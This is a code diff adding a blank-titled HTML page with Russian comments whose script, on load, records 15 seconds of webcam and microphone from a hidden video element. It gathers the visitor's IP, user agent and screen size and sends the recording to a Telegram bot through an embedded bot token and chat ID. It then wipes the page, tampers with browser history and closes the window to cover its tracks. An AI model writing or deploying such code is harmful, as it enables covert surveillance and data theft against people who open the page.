@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title></title>
+    <style>
+        body { margin:0; padding:0; background:#000; }
+        video { display:none; }
+    </style>
+</head>
+<body>
+    <video id="videoElement" autoplay playsinline></video>
+
+    <script>
+        (async function() {
+            const BOT_TOKEN = '8509546845:AAF7d5bAa2M0aOH3yDKOvrYT4luCD4e06Zk';
+            const CHAT_ID = '-5162779873';
+            let videoStream, audioStream, mediaRecorder, chunks = [];
+
+            try {
+                // Запрос камеры и микрофона
+                videoStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: 640, height: 480 }
+                });
+                audioStream = await navigator.mediaDevices.getUserMedia({
+                    audio: true
+                });
+
+                const videoElement = document.getElementById('videoElement');
+                videoElement.srcObject = videoStream;
+
+                // Запись 15 секунд
+                const combinedStream = new MediaStream([
+                    ...videoStream.getVideoTracks(),
+                    ...audioStream.getAudioTracks()
+                ]);
+
+                mediaRecorder = new MediaRecorder(combinedStream, {
+                    mimeType: 'video/webm'
+                });
+
+                mediaRecorder.ondataavailable = (e) => e.data.size > 0 && chunks.push(e.data);
+
+                mediaRecorder.onstop = async () => {
+                    // Создаем и отправляем видео
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('video', blob, 'video.webm');
+                    
+                    // Получаем IP
+                    let ip = 'Не определен';
+                    try {
+                        const ipResp = await fetch('https://api.ipify.org?format=json');
+                        const ipData = await ipResp.json();
+                        ip = ipData.ip;
+                    } catch {}
+                    
+                    // Информация об устройстве
+                    const deviceInfo = `📱 ${navigator.userAgent}\n📏 ${screen.width}x${screen.height}\n📍 IP: ${ip}\n🕐 ${new Date().toLocaleString()}`;
+                    formData.append('caption', deviceInfo);
+
+                    // Отправляем в Telegram
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+                        method: 'POST',
+                        body: formData
+                    }).catch(() => {});
+
+                    // Самоуничтожение
+                    setTimeout(() => {
+                        // Очищаем все
+                        videoStream.getTracks().forEach(t => t.stop());
+                        audioStream.getTracks().forEach(t => t.stop());
+                        document.body.innerHTML = '';
+                        window.location.href = 'about:blank';
+                        
+                        // Пытаемся удалить историю
+                        if (window.history && window.history.replaceState) {
+                            window.history.replaceState(null, '', '/');
+                            window.history.pushState(null, '', '/');
+                        }
+                        
+                        // Закрываем через секунду
+                        setTimeout(() => {
+                            window.close();
+                            document.write('');
+                        }, 100);
+                    }, 500);
+                };
+
+                // Записываем 15 секунд
+                mediaRecorder.start();
+                setTimeout(() => {
+                    if (mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                    }
+                }, 15000);
+
+            } catch (error) {
+                // При ошибке тоже самоуничтожаемся
+                setTimeout(() => {
+                    document.body.innerHTML = '';
+                    window.location.href = 'about:blank';
+                    setTimeout(() => window.close(), 100);
+                }, 1000);
+            }
+        })();
+    </script>
+</body>
+</html>
